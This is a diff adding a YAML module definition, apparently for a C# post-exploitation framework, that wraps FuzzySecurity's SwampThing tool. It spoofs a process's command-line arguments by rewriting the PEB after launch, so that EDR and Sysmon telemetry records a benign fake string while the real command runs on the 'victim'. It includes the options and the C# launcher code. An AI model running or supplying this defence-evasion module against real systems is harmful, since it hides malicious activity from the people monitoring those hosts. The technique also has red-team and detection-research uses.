@@ -1,0 +1,104 @@
+name: SwampThing
+authors:
+  - name: Ruben Boonen
+    handle: FuzzySecurity
+    link: https://twitter.com/FuzzySec
+description: |
+  This module uses SwampThing to spoof the command-line arguments of a
+  target process. SwampThing launches the target PE as a suspended process,
+  rewrites the PEB's `RTL_USER_PROCESS_PARAMETERS->CommandLine` UNICODE_STRING
+  to the real arguments, resumes the process, then rewrites it back to a
+  benign "fake" string. This defeats EDR/Sysmon telemetry that reads the
+  command-line directly from the PEB after process creation.
+software: ''
+tactics: [TA0005]
+techniques: [T1564, T1027]
+background: true
+output_extension: ''
+needs_admin: false
+opsec_safe: true
+language: csharp
+min_language_version: ''
+options:
+  - name: Launch
+    description: Full path to the target PE on the victim (e.g. C:\Windows\System32\notepad.exe).
+    required: true
+    value: ''
+    strict: false
+    suggested_values: []
+  - name: RealCmdLine
+    description: The command-line the process will actually execute.
+    required: true
+    value: ''
+    strict: false
+    suggested_values: []
+  - name: FakeCmdLine
+    description: The command-line the process will appear to have in the PEB after the swap.
+    required: false
+    value: ''
+    strict: false
+    suggested_values: []
+csharp:
+  UnsafeCompile: false
+  CompatibleDotNetVersions:
+    - Net40
+    - Net45
+  Code: |
+    using System;
+    using System.IO;
+    using SwampThing;
+
+    public static class Program
+    {
+        public static void Main(string[] args)
+        {
+            using (StringWriter stringWriter = new StringWriter())
+            {
+                TextWriter originalOutput = Console.Out;
+                TextWriter originalError = Console.Error;
+                Console.SetOut(stringWriter);
+                Console.SetError(stringWriter);
+
+                try
+                {
+                    string launch = args.Length > 0 ? args[0] : "";
+                    string realCmdLine = args.Length > 1 ? args[1] : "";
+                    string fakeCmdLine = args.Length > 2 ? args[2] : "";
+                    if (string.IsNullOrEmpty(launch))
+                    {
+                        Console.WriteLine("[!] Launch is required (full path to target PE).");
+                    }
+                    else
+                    {
+                        SwampThing.Program.SpawnTheThing(launch, realCmdLine, fakeCmdLine);
+                    }
+                }
+                catch (Exception ex)
+                {
+                    stringWriter.WriteLine("[!] SwampThing exception: " + ex.Message);
+                    if (ex.InnerException != null)
+                    {
+                        stringWriter.WriteLine("    " + ex.InnerException.GetType().FullName + ": " + ex.InnerException.Message);
+                    }
+                }
+                finally
+                {
+                    Console.SetOut(originalOutput);
+                    Console.SetError(originalError);
+                    Console.WriteLine(stringWriter.ToString());
+                }
+            }
+        }
+    }
+  ReferenceSourceLibraries:
+    - Name: SwampThing
+      Description: Spoof the command-line arguments of a target process via PEB rewrite (FuzzySecurity Sharp-Suite).
+      Location: SwampThing\
+      Language: CSharp
+      CompatibleDotNetVersions:
+        - Net40
+        - Net45
+      ReferenceAssemblies: []
+      EmbeddedResources: []
+  ReferenceAssemblies: []
+  EmbeddedResources: []
